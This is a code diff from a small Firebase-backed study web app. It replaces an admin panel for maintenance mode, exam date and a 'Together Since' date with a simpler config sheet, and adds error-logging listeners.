-  b.innerHTML=`<div class="fld"><label>Maintenance Mode</label><button class="btn-mini ${CFG.maintenance?'btn-red on':'btn-gr'}" style="width:100%;padding:12px;" onclick="toggleMaintenance()">${CFG.maintenance?'🔴 ON':'🟢 OFF'}</button></div><div class="fld"><label>Maintenance Message</label><input class="inp flat" id="cfgMaintMsg" value="${esc(CFG.maintenanceMsg||'')}" placeholder="We'll be back soon!"><button class="btn-mini btn-bl" style="width:100%;margin-top:8px;padding:10px;" onclick="saveMaintMsg()">Save</button></div><div class="fld"><label>Exam Date</label><input class="inp flat" id="cfgExamDate" type="date" value="${CFG.examDate?new Date(CFG.examDate).toISOString().slice(0,10):''}"><button class="btn-mini btn-bl" style="width:100%;margin-top:8px;padding:10px;" onclick="saveExamDate()">Save</button></div><div class="fld"><label>Together Since 💕</label><input class="inp flat" id="cfgTogether" type="date" value="${CFG.togetherSince?new Date(CFG.togetherSince).toISOString().slice(0,10):''}"><button class="btn-mini btn-bl" style="width:100%;margin-top:8px;padding:10px;" onclick="saveTogether()">Save</button></div>`;
-}
-window.toggleMaintenance=async function(){await update(ref(db,"config"),{maintenance:!CFG.maintenance});toast(CFG.maintenance?"OFF":"ON");setTimeout(renderAdminTab,400)};
-window.saveMaintMsg=async function(){const msg=document.getElementById("cfgMaintMsg").value.trim();await update(ref(db,"config"),{maintenanceMsg:msg});toast("Saved ✅")};
-window.saveExamDate=async function(){const d=document.getElementById("cfgExamDate").value;await update(ref(db,"config"),{examDate:d?new Date(d).getTime():null});toast("Saved ✅")};
-window.saveTogether=async function(){const d=document.getElementById("cfgTogether").value;await update(ref(db,"config"),{togetherSince:d?new Date(d).getTime():null});toast("Saved ✅")};
+window.delPeriod=async function(day,pid){await remove(ref(db,`timetable/${day}/${pid}`));toast("Deleted");adminTimetable()};
 
-window.openSheet=function(html){$("sheetIn").innerHTML=html;$("sheet").classList.add("on")};
-window.closeSheet=function(){$("sheet").classList.remove("on");endVideoWatch()};
+window.adminConfig=async function(){
+  const cfg=await get(ref(db,"config"));
+  const c=cfg.val()||{};
+  openSheet(`<h3>App Config</h3>
+    <div class="fld"><label>Maintenance Mode</label><input class="inp" id="cfgMaint" type="checkbox" ${c.maintenance?"checked":""} style="width:auto;"></div>
+    <div class="fld"><label>Together Since (ms timestamp)</label><input class="inp" id="cfgTogether" value="${c.togetherSince||""}" placeholder="e.g. 1700000000000"></div>
+    <div class="fld"><label>Exam Date (ms timestamp)</label><input class="inp" id="cfgExam" value="${c.examDate||""}"></div>
+    <button class="btn1" style="margin-top:16px;" onclick="saveConfig()"><i class="fas fa-save"></i> Save</button>
+  `);
+};
 
-console.log("✅ LERN X v2.4 — Full monitoring suite loaded");
+window.saveConfig=async function(){
+  const d={};
+  d.maintenance=document.getElementById("cfgMaint").checked;
+  const t=document.getElementById("cfgTogether").value.trim();
+  const e=document.getElementById("cfgExam").value.trim();
+  if(t)d.togetherSince=parseInt(t);
+  if(e)d.examDate=parseInt(e);
+  await update(ref(db,"config"),d);
+  toast("Saved ✅");
+  closeSheet();
+};
+
+/* ═══ BROWSER EVENTS ═══ */
+window.addEventListener("error",e=>console.error("[GLOBAL ERROR]",e.error||e.message));
+window.addEventListener("unhandledrejection",e=>console.error("[UNHANDLED PROMISE]",e.reason));
+
 </script>
 </body>
 </html>
